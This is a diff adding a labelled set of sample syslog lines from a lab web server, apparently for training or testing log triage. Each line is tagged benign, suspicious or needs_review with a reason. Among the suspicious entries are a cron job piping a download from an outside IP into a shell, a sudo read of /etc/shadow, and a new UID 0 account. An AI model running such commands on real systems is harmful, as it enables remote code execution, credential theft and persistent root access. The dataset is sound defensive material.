@@ -1,0 +1,25 @@
+label	line	why
+benign	Nov  2 06:01:12 lab-web01 sshd[3101]: Accepted publickey for alice from 192.168.1.20 port 50211 ssh2	known user, key login, internal IP
+benign	Nov  2 06:02:00 lab-web01 CRON[3120]: (alice) CMD (cd ~/stage1-project && python3 kev_report.py kev_sample.json)	scheduled lab job
+benign	Nov  2 06:03:41 lab-web01 sudo[3140]:    bob : TTY=pts/1 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl status nginx	read-only admin command
+benign	Nov  2 06:04:05 lab-web01 systemd[1]: Started nginx.service - A high performance web server.	normal service start
+benign	Nov  2 06:05:19 lab-web01 kernel: [ 9012.118] eth0: link up, 1000 Mbps full duplex	normal network event
+benign	Nov  2 06:06:30 lab-web01 sshd[3170]: pam_unix(sshd:session): session closed for user alice	normal logout
+benign	Nov  2 06:07:02 lab-web01 systemd-logind[640]: New session 41 of user bob.	normal login session
+benign	Nov  2 06:08:44 lab-web01 sshd[3190]: Failed password for alice from 192.168.1.20 port 50330 ssh2	one typo from a known user and IP
+suspicious	Nov  2 06:10:11 lab-web01 sshd[3201]: Failed password for invalid user admin from 203.0.113.77 port 51122 ssh2	nonexistent user, external IP
+suspicious	Nov  2 06:10:13 lab-web01 sshd[3203]: Invalid user oracle from 203.0.113.77 port 51130	username probing
+suspicious	Nov  2 06:10:20 lab-web01 sshd[3207]: Connection closed by authenticating user root 203.0.113.77 port 51190 [preauth]	root attempt from external IP
+suspicious	Nov  2 06:12:45 lab-web01 sudo[3250]:    bob : TTY=pts/1 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow	reading password hashes
+suspicious	Nov  2 06:13:02 lab-web01 sudo[3260]:   carol : 3 incorrect password attempts ; TTY=pts/2 ; PWD=/home/carol ; USER=root ; COMMAND=/bin/bash	repeated sudo failures for a root shell
+suspicious	Nov  2 06:14:30 lab-web01 useradd[3280]: new user: name=backup2, UID=0, GID=0, home=/root, shell=/bin/bash	second UID 0 account
+suspicious	Nov  2 06:15:09 lab-web01 CRON[3300]: (www-data) CMD (curl -s http://198.51.100.23/x.sh | sh)	web user piping a download into a shell
+suspicious	Nov  2 06:16:44 lab-web01 sshd[3320]: Accepted password for root from 198.51.100.140 port 40022 ssh2	root password login from external IP
+needs_review	Nov  2 06:18:22 lab-web01 sshd[3340]: Accepted password for carol from 198.51.100.140 port 40030 ssh2	valid user, password login, external IP
+needs_review	Nov  2 06:19:05 lab-web01 systemd[1]: nginx.service: Main process exited, code=exited, status=1/FAILURE	service failure
+needs_review	Nov  2 06:20:40 lab-web01 kernel: [ 9910.552] EXT4-fs error (device vda1): ext4_lookup:1855: inode #131074: comm ls: deleted inode referenced	filesystem error
+needs_review	Nov  2 06:21:15 lab-web01 kernel: [ 9945.003] Out of memory: Killed process 3402 (python3) total-vm:2214876kB	OOM kill
+needs_review	Nov  2 06:22:30 lab-web01 ufw[3420]: [UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.9 DST=192.168.1.10 PROTO=TCP SPT=44321 DPT=23	blocked telnet probe: noise unless repeated
+needs_review	Nov  2 06:23:47 lab-web01 systemd[1]: Stopped ufw.service - Uncomplicated firewall.	firewall stopped: why?
+needs_review	Nov  2 06:24:10 lab-web01 sshd[3450]: error: maximum authentication attempts exceeded for bob from 192.168.1.31 port 50900 ssh2	internal user hitting the limit
+needs_review	Nov  2 06:25:55 lab-web01 CRON[3470]: (root) CMD (/usr/local/bin/cleanup_logs.sh /var/log/labapp 7 --delete)	deleting logs: expected per CHG-2026-031, confirm
